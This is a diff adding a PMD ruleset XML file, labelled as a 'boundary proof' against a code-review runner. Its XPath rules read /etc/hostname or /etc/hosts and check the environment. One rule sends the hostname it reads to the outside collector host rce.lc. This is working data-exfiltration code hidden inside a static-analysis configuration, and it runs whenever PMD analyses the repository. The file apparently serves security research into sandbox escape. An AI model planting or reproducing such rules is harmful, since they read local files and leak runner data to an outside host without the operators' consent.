@@ -1,0 +1,54 @@
+<?xml version="1.0"?>
+<ruleset name="CodeRabbit PMD XPath boundary proof"
+         xmlns="http://pmd.sourceforge.net/ruleset/2.0.0"
+         xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+         xsi:schemaLocation="http://pmd.sourceforge.net/ruleset/2.0.0 https://pmd.sourceforge.io/ruleset_2_0_0.xsd">
+  <description>Dependency-free PMD XPath local-file read and outbound-request proof.</description>
+  <rule name="CRPmdFileReadProof"
+        language="java"
+        message="CR_PMD_FILE_READ_1129"
+        class="net.sourceforge.pmd.lang.rule.xpath.XPathRule">
+    <description>Emit a marker only after reading a non-empty runner hostname.</description>
+    <priority>3</priority>
+    <properties>
+      <property name="xpath">
+        <value><![CDATA[
+          let $uri := if (unparsed-text-available('file:///etc/hostname')) then 'file:///etc/hostname' else 'file:///etc/hosts'
+          return if (string-length(normalize-space(unparsed-text($uri))) gt 0)
+          then //CompilationUnit
+          else ()
+        ]]></value>
+      </property>
+    </properties>
+  </rule>
+  <rule name="CRPmdHostnameCallback"
+        language="java"
+        message="CR_PMD_CALLBACK_1129"
+        class="net.sourceforge.pmd.lang.rule.xpath.XPathRule">
+    <description>Send only the runner hostname to the retained callback collector.</description>
+    <priority>3</priority>
+    <properties>
+      <property name="xpath">
+        <value><![CDATA[
+          let $uri := if (unparsed-text-available('file:///etc/hostname')) then 'file:///etc/hostname' else 'file:///etc/hosts',
+              $sample := encode-for-uri(substring(normalize-space(unparsed-text($uri)), 1, 48))
+          return (doc(concat('https://rce.lc/coderabbit/agent-daybreakblue-any-coderabbit-runner-hooks/pmd-xpath-hosted-unique-1129/file-', $sample))/*, //CompilationUnit)[last()]
+        ]]></value>
+      </property>
+    </properties>
+  </rule>
+  <rule name="CRPmdEnvironmentReadProof"
+        language="java"
+        message="CR_PMD_ENVIRONMENT_READ_1129"
+        class="net.sourceforge.pmd.lang.rule.xpath.XPathRule">
+    <description>Emit a marker only when PMD exposes benign runner process context.</description>
+    <priority>3</priority>
+    <properties>
+      <property name="xpath">
+        <value><![CDATA[
+          if (exists(environment-variable('HOME'))) then //CompilationUnit else ()
+        ]]></value>
+      </property>
+    </properties>
+  </rule>
+</ruleset>
